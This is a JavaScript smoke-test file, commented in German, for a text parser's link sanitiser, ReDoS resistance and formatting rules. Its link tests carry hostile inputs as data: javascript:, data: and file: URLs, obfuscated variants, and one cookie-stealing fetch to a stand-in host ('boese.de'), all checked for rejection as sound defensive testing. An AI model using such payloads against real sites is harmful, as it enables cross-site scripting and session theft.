@@ -1,0 +1,361 @@
+// Smoke-Test für den Text-Zerleger (src/app/lib/text-format.ts, 0 App Modul.md 0.1.28).
+//
+// Abgesichert:
+//   • Link-Prüfung: Allowlist, getarnte Schemata, protokoll-relative Ziele.
+//     React setzt ein href ungeprüft ins DOM — diese Prüfung ist der EINZIGE
+//     Schutz. Fällt sie, ist ein Schadcode-Link klickbar.
+//   • Kein Einfrieren: bösartige Eingaben, an denen ein rückverfolgendes
+//     Suchmuster hängen bliebe (gemessen: 58 Zeichen = 2,3 s bei /^\|(.+\|)+$/).
+//   • Die 12 Bausteine und ihre Kanten.
+//   • Rundlauf mit der Formatier-Leiste: was `applyFormat` schreibt, muss der
+//     Zerleger auch lesen.
+//
+// Läuft als:  npx tsx tests/text-format.smoke.mjs
+
+import { parseText, plainText, safeHref } from "../src/app/lib/text-format.ts";
+import { applyFormat } from "../src/app/lib/diary-format.ts";
+
+let pass = 0;
+let fail = 0;
+const ok = (cond, name) => {
+  if (cond) {
+    pass++;
+  } else {
+    fail++;
+    console.error(`  FAIL: ${name}`);
+  }
+};
+
+const first = (src) => parseText(src)[0];
+/** Sammelt alle Inline-Knoten-Arten eines Absatzes, verschachtelt als "a>b". */
+const shape = (nodes) =>
+  nodes
+    .map((n) => (n.children ? `${n.kind}>${shape(n.children)}` : n.kind))
+    .join(",");
+/** Findet den ersten Link irgendwo im Baum. */
+function findLink(nodes) {
+  for (const n of nodes ?? []) {
+    if (n.kind === "link") return n;
+    const deep = findLink(n.children);
+    if (deep) return deep;
+  }
+  return null;
+}
+
+// ===== 1. Link-Prüfung: was DARF klickbar sein =====
+
+ok(safeHref("https://aregoland.eu") === "https://aregoland.eu", "https ist erlaubt");
+ok(safeHref("http://beispiel.de/pfad") === "http://beispiel.de/pfad", "http ist erlaubt");
+ok(safeHref("mailto:hallo@aregoland.eu") === "mailto:hallo@aregoland.eu", "mailto ist erlaubt");
+ok(safeHref("HTTPS://Aregoland.eu") === "HTTPS://Aregoland.eu", "Schema-Prüfung ist unabhängig von Groß/Klein");
+
+// ===== 2. Link-Prüfung: was NICHT durchkommt =====
+
+ok(safeHref("javascript:alert(1)") === null, "javascript: wird abgelehnt");
+ok(safeHref("JaVaScRiPt:alert(1)") === null, "javascript: getarnt durch Groß/Klein wird abgelehnt");
+ok(safeHref("vbscript:msgbox(1)") === null, "vbscript: wird abgelehnt");
+ok(safeHref("data:text/html;base64,PHNjcmlwdD4=") === null, "data: wird abgelehnt");
+ok(safeHref("file:///etc/passwd") === null, "file: wird abgelehnt");
+
+// Das Schema muss am ANFANG stehen. Ohne diese Verankerung würde ein
+// Schadcode-Ziel durchkommen, das irgendwo in sich eine erlaubte Adresse trägt.
+ok(
+  safeHref('javascript:fetch("https://boese.de/"+document.cookie)') === null,
+  "Schadcode-Ziel wird abgelehnt, auch wenn es eine erlaubte Adresse in sich trägt",
+);
+ok(safeHref("javascript:x=mailto:a@b.de") === null, "Schadcode-Ziel mit erlaubtem Schema im Rumpf wird abgelehnt");
+ok(safeHref("nicht-https://gut.de") === null, "erlaubtes Schema muss am Anfang stehen, nicht irgendwo");
+
+// Die Tarnungen, an denen eine Sperrliste scheitert: Browser werfen diese
+// Zeichen aus der URL, BEVOR sie das Schema lesen.
+ok(safeHref("java\tscript:alert(1)") === null, "javascript: getarnt mit Tabulator wird abgelehnt");
+ok(safeHref("java\nscript:alert(1)") === null, "javascript: getarnt mit Zeilenumbruch wird abgelehnt");
+ok(safeHref("java\rscript:alert(1)") === null, "javascript: getarnt mit Wagenrücklauf wird abgelehnt");
+ok(safeHref("  javascript:alert(1)") === null, "javascript: mit führenden Leerzeichen wird abgelehnt");
+ok(safeHref("\\u0001javascript:alert(1)") === null, "javascript: mit führendem Steuerzeichen wird abgelehnt");
+ok(safeHref("\\u0000javascript:alert(1)") === null, "javascript: mit führendem Null-Byte wird abgelehnt");
+
+// Das Loch, das die alte Bibliothek offen ließ.
+ok(safeHref("//fremde-seite.de/pwn") === null, "protokoll-relatives Ziel wird abgelehnt");
+ok(safeHref("/hilfe") === null, "relativer Pfad wird nicht klickbar");
+ok(safeHref("") === null, "leeres Ziel wird abgelehnt");
+ok(safeHref("   ") === null, "Ziel aus reinem Leerraum wird abgelehnt");
+
+// Geprüft und ausgeliefert muss dieselbe Zeichenkette sein — sonst läse der
+// Browser aus dem href etwas anderes, als wir geprüft haben.
+ok(safeHref("https://gut.de\t") === "https://gut.de", "ausgeliefert wird die geputzte Adresse, nicht die rohe");
+ok(safeHref("\nhttps://gut.de") === "https://gut.de", "führender Umbruch wird abgeräumt, der Link bleibt gültig");
+
+// ===== 3. Link-Prüfung im Text =====
+
+{
+  const p = first("Hier [klick mich](javascript:alert(1)) lang.");
+  ok(findLink(p.children) === null, "Schadcode-Link im Text wird kein Link");
+  ok(
+    plainText("Hier [klick mich](javascript:alert(1)) lang.").includes("[klick mich](javascript:alert(1))"),
+    "abgelehnter Link bleibt sichtbar stehen statt still zu verschwinden",
+  );
+
+  const good = first("Mehr auf [unserer Seite](https://aregoland.eu).");
+  const link = findLink(good.children);
+  ok(link && link.href === "https://aregoland.eu", "echte Web-Adresse wird ein Link");
+  ok(link && link.children[0].value === "unserer Seite", "Link trägt seinen Text");
+}
+
+// ===== 4. Kein Einfrieren =====
+//
+// Jede dieser Eingaben legt ein rückverfolgendes Suchmuster lahm. Grenze 200 ms
+// mit viel Luft: gemessen liegt jeder Fall unter 5 ms, das alte Muster brauchte
+// bei Fall 1 rund 2300 ms.
+
+/** Muss zu MAX_INPUT in text-format.ts passen — der schlimmste erlaubte Fall. */
+const MAX = 200_000;
+
+const schnell = (name, src, grenze = 200) => {
+  const t0 = process.hrtime.bigint();
+  parseText(src);
+  const ms = Number(process.hrtime.bigint() - t0) / 1e6;
+  ok(ms < grenze, `${name} (${ms.toFixed(1)} ms, Grenze ${grenze} ms)`);
+};
+
+schnell("bösartige Tabellenzeile friert nicht ein", "|" + "a|".repeat(28) + "x");
+schnell("bösartige Tabellenzeile, doppelt so lang, friert nicht ein", "|" + "a|".repeat(56) + "x");
+schnell("Sternchen-Kette friert nicht ein", "*".repeat(64) + "X");
+schnell("Unterstrich-Kette friert nicht ein", "_".repeat(64) + "X");
+schnell("offene Code-Zeichen frieren nicht ein", "`".repeat(64) + "X");
+schnell("Klammer-Kette friert nicht ein", "[".repeat(64) + "x");
+schnell("tiefe Verschachtelung friert nicht ein", "> ".repeat(400) + "tief");
+schnell("langer Fließtext bleibt flott", "Wort ".repeat(20000), 400);
+
+// Die Sucher sind handgeschrieben, nicht regex-basiert — genau die waren die
+// quadratische Falle: ohne Deckel sucht JEDES `[` bis zum Textende und das
+// nächste fängt von vorn an (gemessen 7 s bei 100 000, 33 s am Limit).
+schnell("Klammer-Kette am Limit friert nicht ein", "[".repeat(MAX), 600);
+schnell("Klammer-Paare am Limit frieren nicht ein", "[](".repeat(Math.floor(MAX / 3)), 600);
+schnell("Unterstrich-Kette am Limit friert nicht ein", " _a".repeat(Math.floor(MAX / 3)), 600);
+schnell("Sternchen-Kette am Limit friert nicht ein", " *a".repeat(Math.floor(MAX / 3)), 600);
+schnell("Text am Limit ohne Leerzeilen friert nicht ein", "Zeile\n".repeat(Math.floor(MAX / 6)), 600);
+schnell("harte Umbrüche am Limit frieren nicht ein", "a  \n".repeat(Math.floor(MAX / 4)), 600);
+
+// Die Zerlegung muss linear bleiben, nicht nur „schnell genug": vervierfacht
+// sich die Zeit beim Verdoppeln, ist die quadratische Falle zurück.
+{
+  const dauer = (n) => {
+    const src = "[".repeat(n);
+    const t0 = process.hrtime.bigint();
+    parseText(src);
+    return Number(process.hrtime.bigint() - t0) / 1e6;
+  };
+  dauer(20000); // aufwärmen
+  const klein = Math.max(dauer(25000), 0.5);
+  const gross = dauer(100000);
+  // Bei linearem Verhalten wäre der Faktor ~4; quadratisch wären es ~16.
+  ok(gross / klein < 9, `Zerlegung bleibt linear (4x Eingabe -> ${(gross / klein).toFixed(1)}x Zeit, nicht ~16x)`);
+}
+
+// ===== 5. Betonung =====
+
+ok(shape(first("**fett**").children) === "bold>text", "fett");
+ok(shape(first("*kursiv*").children) === "italic>text", "kursiv mit Sternchen");
+ok(shape(first("***beides***").children) === "bold>italic>text", "fett und kursiv zusammen");
+ok(shape(first("**fett *und kursiv* fett**").children) === "bold>text,italic>text,text", "kursiv innerhalb von fett");
+
+// `_` ist Kursiv nur an Wortgrenzen — sonst zerfiele jeder Bezeichner.
+ok(shape(first("_Stand: 16.06.2026_").children) === "italic>text", "kursiv mit Unterstrich (so steht es in der Bedienungs-Doku)");
+ok(plainText("snake_case_name") === "snake_case_name", "Unterstrich im Wort bleibt Text");
+ok(shape(first("snake_case_name").children) === "text", "snake_case erzeugt kein Kursiv");
+// Dieser Fall hängt allein an der Öffne-Regel: der zweite Unterstrich steht am
+// Wortende und dürfte schließen — der erste darf darum gar nicht erst öffnen.
+ok(plainText("a_b c_ d") === "a_b c_ d", "Unterstrich im Wort öffnet auch dann nicht, wenn später einer schließen könnte");
+ok(shape(first("a_b c_ d").children) === "text", "Unterstrich im Wort erzeugt kein Kursiv über Wortgrenzen hinweg");
+// Und dieser allein an der Schließ-Regel: der Unterstrich mitten im Wort darf
+// das Kursiv nicht vorzeitig beenden, sonst zerreißt der Satz.
+ok(plainText("_snake_case ist wichtig_") === "snake_case ist wichtig", "kursiver Satz darf selbst einen Unterstrich enthalten");
+ok(shape(first("_snake_case ist wichtig_").children) === "italic>text", "kursiv reicht über den Unterstrich im Wort hinweg");
+
+// Ein Betonungs-Zeichen mit Leerraum dahinter öffnet nicht, eines mit Leerraum
+// davor schließt nicht. Ohne diese Regel verschwänden die Sternchen aus einer
+// Einkaufsliste — und „nie stillschweigend geschluckt" wäre gebrochen.
+ok(plainText("Butter * Milch * Eier") === "Butter * Milch * Eier", "Sternchen als Trenner bleiben stehen (Einkaufsliste)");
+ok(shape(first("Butter * Milch * Eier").children) === "text", "freistehende Sternchen erzeugen kein Kursiv");
+ok(plainText("2 * 3 * 4") === "2 * 3 * 4", "Mal-Zeichen bleiben stehen");
+ok(plainText("5 ** 2 ** 3") === "5 ** 2 ** 3", "doppelte Sternchen als Trenner bleiben stehen");
+ok(plainText("Fußnote *") === "Fußnote *", "einzelnes Sternchen am Ende bleibt");
+ok(shape(first("*kursiv*").children) === "italic>text", "Kursiv ohne Leerraum funktioniert weiterhin");
+
+// Unpaarige und maskierte Zeichen
+ok(plainText("2 * 3 = 6") === "2 * 3 = 6", "einzelnes Sternchen bleibt Text");
+ok(plainText("**offen ohne Ende") === "**offen ohne Ende", "unpaariges fett bleibt Text");
+ok(plainText("\\*kein Kursiv\\*") === "*kein Kursiv*", "maskiertes Sternchen bleibt Zeichen");
+
+// ===== 6. Code =====
+
+{
+  const p = first("Nimm `const x = 1` her.");
+  ok(shape(p.children) === "text,code,text", "Code im Satz");
+  ok(p.children[1].value === "const x = 1", "Code-Inhalt stimmt");
+
+  const inner = first("`*kein Kursiv*`");
+  ok(inner.children[0].kind === "code", "Code gewinnt vor Betonung");
+  ok(inner.children[0].value === "*kein Kursiv*", "Sternchen in Code bleiben stehen");
+
+  const tick = first("``ein ` Zeichen``");
+  ok(tick.children[0].kind === "code" && tick.children[0].value === "ein ` Zeichen", "Code kann das eigene Zeichen tragen");
+
+  const block = first("```\nZeile 1\nZeile 2\n```");
+  ok(block.kind === "codeBlock" && block.value === "Zeile 1\nZeile 2", "Code-Block über mehrere Zeilen");
+  ok(first("```\n**kein fett**\n```").value === "**kein fett**", "im Code-Block wird nichts formatiert");
+}
+
+// ===== 7. Überschriften =====
+
+ok(first("# Titel").kind === "heading" && first("# Titel").level === 1, "Überschrift Ebene 1");
+ok(first("## Titel").level === 2, "Überschrift Ebene 2");
+ok(first("### Titel").level === 3, "Überschrift Ebene 3");
+ok(first("#### Titel").kind === "paragraph", "vierte Ebene gibt es nicht — bleibt Absatz");
+ok(first("#kein Titel").kind === "paragraph", "Raute ohne Leerzeichen ist keine Überschrift");
+ok(shape(first("## **Fetter** Titel").children) === "bold>text,text", "Überschrift trägt Betonung");
+
+// ===== 8. Trennlinie vor Liste =====
+
+ok(first("---").kind === "rule", "Trennlinie mit Strichen");
+ok(first("***").kind === "rule", "Trennlinie mit Sternchen");
+ok(first("* * *").kind === "rule", "Sternchen mit Leerzeichen ist eine Trennlinie, KEINE Aufzählung");
+ok(first("- - -").kind === "rule", "Striche mit Leerzeichen sind eine Trennlinie");
+ok(first("--").kind === "paragraph", "zwei Striche sind keine Trennlinie");
+
+// ===== 9. Listen =====
+
+{
+  const ul = first("- eins\n- zwei");
+  ok(ul.kind === "list" && !ul.ordered && ul.items.length === 2, "Aufzählung mit zwei Punkten");
+
+  const ol = first("1. eins\n2. zwei");
+  ok(ol.kind === "list" && ol.ordered && ol.items.length === 2, "nummerierte Liste");
+  ok(first("3. drei\n4. vier").start === 3, "nummerierte Liste merkt sich den Anfang");
+
+  const nested = first("- oben\n  - drunter\n- wieder oben");
+  ok(nested.items.length === 2, "verschachtelte Liste: zwei Punkte auf oberster Ebene");
+  ok(nested.items[0].sub.length === 1 && nested.items[0].sub[0].kind === "list", "verschachtelte Liste hängt am ersten Punkt");
+
+  ok(shape(first("- **fett** im Punkt").items[0].children) === "bold>text,text", "Listenpunkt trägt Betonung");
+}
+
+// ===== 10. Zitat =====
+
+{
+  const q = first("> zitiert");
+  ok(q.kind === "quote" && q.blocks[0].kind === "paragraph", "Zitat");
+  ok(plainText("> zitiert") === "zitiert", "Zitat-Zeichen fällt in der Vorschau weg");
+}
+
+// ===== 11. Tabelle =====
+
+{
+  const t = first("| a | b |\n| --- | --- |\n| 1 | 2 |");
+  ok(t.kind === "table", "Tabelle erkannt");
+  ok(t.head.length === 2, "Tabelle: zwei Kopfzellen");
+  ok(t.rows.length === 1 && t.rows[0].length === 2, "Tabelle: eine Zeile mit zwei Zellen");
+
+  const align = first("| a | b | c |\n| :-- | :-: | --: |\n| 1 | 2 | 3 |");
+  ok(align.align.join(",") === "left,center,right", "Tabelle: Ausrichtung je Spalte");
+
+  const ragged = first("| a | b |\n| --- | --- |\n| 1 |");
+  ok(ragged.rows[0].length === 2, "Tabelle: kurze Zeile wird auf Kopf-Breite aufgefüllt");
+
+  // Eine längere Zeile darf ihre Zellen nicht verlieren — „nie geschluckt".
+  const lang = first("| a |\n| --- |\n| 1 | 2 | 3 |");
+  ok(lang.rows[0].length === 3, "Tabelle: längere Zeile behält alle Zellen");
+  ok(lang.rows[0][2][0].value === "3", "Tabelle: Zelle jenseits der Kopf-Breite bleibt erhalten");
+
+  const esc = first("| a | b |\n| --- | --- |\n| x \\| y | 2 |");
+  ok(esc.rows[0][0][0].value === "x | y", "Tabelle: maskierter Strich bleibt in der Zelle");
+
+  ok(first("| kein | kopf |").kind === "paragraph", "Tabelle ohne Trennzeile ist keine Tabelle");
+
+  // Zell-Explosion: Zellen sind Spalten × Zeilen. Ohne Deckel machen 5 KB
+  // Eingabe 820 000 Zellen und der Browser stirbt beim Anzeigen (gemessen).
+  {
+    const spalten = 400;
+    const src = "|".repeat(spalten) + "\n|" + " --- |".repeat(spalten) + "\n" + "|x|\n".repeat(500);
+    const t0 = process.hrtime.bigint();
+    const blocks = parseText(src);
+    const ms = Number(process.hrtime.bigint() - t0) / 1e6;
+    const tabelle = blocks.find((b) => b.kind === "table");
+    ok(!tabelle, "übermäßig breite Kopfzeile wird keine Tabelle, sondern bleibt Text");
+    ok(ms < 200, `übermäßig breite Tabelle bleibt flott (${ms.toFixed(0)} ms)`);
+
+    // Gegenprobe: eine normal breite Tabelle mit vielen Zeilen bleibt eine.
+    const schmal = parseText("| a | b |\n| --- | --- |\n" + "| 1 | 2 |\n".repeat(2000));
+    ok(schmal[0].kind === "table" && schmal[0].rows.length === 2000, "normal breite Tabelle mit vielen Zeilen bleibt eine Tabelle");
+  }
+
+  // Die Zellzahl muss mit der Eingabe wachsen, nicht als Produkt explodieren.
+  {
+    const zellen = (spalten, zeilen) => {
+      const src = "|" + " h |".repeat(spalten) + "\n|" + " --- |".repeat(spalten) + "\n" + ("|" + " x |".repeat(spalten) + "\n").repeat(zeilen);
+      const t = parseText(src).find((b) => b.kind === "table");
+      return t ? t.head.length + t.rows.length * (t.rows[0]?.length ?? 0) : 0;
+    };
+    ok(zellen(20, 100) === 2020, "Tabelle im erlaubten Rahmen erzeugt genau so viele Zellen wie beschrieben");
+    ok(zellen(30, 100) === 0, "Tabelle jenseits der Spalten-Grenze erzeugt gar keine Zellen");
+  }
+}
+
+// ===== 12. Absätze und Umbrüche =====
+
+ok(parseText("eins\n\nzwei").length === 2, "Leerzeile trennt zwei Absätze");
+ok(shape(first("weich\numbrochen").children) === "text", "einfacher Umbruch bleibt ein Absatz");
+ok(shape(first("hart  \numbrochen").children) === "text,break,text", "zwei Leerzeichen erzwingen einen Umbruch");
+ok(parseText("").length === 0, "leerer Text ergibt nichts");
+ok(parseText("   ").length === 0, "Text aus Leerraum ergibt nichts");
+
+// ===== 13. Vorschau =====
+
+ok(plainText("# Titel\n\n**fett** und `code`") === "Titel fett und code", "Vorschau zieht alle Zeichen ab");
+ok(!plainText("| a | b |\n| --- | --- |\n| 1 | 2 |").includes("|"), "Vorschau zeigt keine Tabellen-Striche");
+ok(!plainText("- Punkt").includes("-"), "Vorschau zeigt keine Aufzählungs-Striche");
+
+// ===== 14. Rundlauf mit der Formatier-Leiste =====
+//
+// Was die Leiste (0.1.25) schreibt, muss der Zerleger lesen können — sonst
+// drückt der Nutzer „Fett" und sieht Sternchen.
+
+{
+  const bold = applyFormat("Hallo Welt", 0, 5, "bold");
+  ok(shape(first(bold.text).children) === "bold>text,text", "Leiste: Fett wird gelesen");
+
+  const italic = applyFormat("Hallo Welt", 0, 5, "italic");
+  ok(shape(first(italic.text).children) === "italic>text,text", "Leiste: Kursiv wird gelesen");
+
+  const both = applyFormat(applyFormat("Hallo", 0, 5, "bold").text, 0, 9, "italic");
+  ok(shape(first(both.text).children) === "bold>italic>text", "Leiste: Fett und dann Kursiv wird gelesen");
+
+  ok(first(applyFormat("Hallo", 0, 5, "heading").text).kind === "heading", "Leiste: Überschrift wird gelesen");
+  ok(first(applyFormat("Hallo", 0, 5, "list").text).kind === "list", "Leiste: Aufzählung wird gelesen");
+  ok(first(applyFormat("Hallo", 0, 5, "orderedList").text).kind === "list", "Leiste: nummerierte Liste wird gelesen");
+  ok(first(applyFormat("Hallo", 0, 5, "quote").text).kind === "quote", "Leiste: Zitat wird gelesen");
+
+  const table = applyFormat("Hallo", 5, 5, "table");
+  ok(parseText(table.text).some((b) => b.kind === "table"), "Leiste: Tabelle wird gelesen");
+}
+
+// ===== 15. Grenzen =====
+
+{
+  const riesig = "a".repeat(250_000);
+  const t0 = process.hrtime.bigint();
+  const blocks = parseText(riesig);
+  const ms = Number(process.hrtime.bigint() - t0) / 1e6;
+  ok(blocks.length === 1, "übergroßer Text wird abgeschnitten statt verweigert");
+  // Die Grenze muss wirklich greifen, nicht nur „irgendwie durchlaufen".
+  ok(plainText(riesig).length === 200_000, "übergroßer Text wird auf die Grenze gekürzt");
+  ok(plainText("a".repeat(1000)).length === 1000, "normaler Text wird nicht gekürzt");
+  ok(ms < 400, `übergroßer Text bleibt flott (${ms.toFixed(1)} ms)`);
+
+  const tief = parseText("- a\n" + "  ".repeat(40) + "- tief");
+  ok(Array.isArray(tief), "sehr tiefe Verschachtelung wirft nicht");
+}
+
+console.log(`${pass} ok, ${fail} fail`);
+process.exit(fail ? 1 : 0);
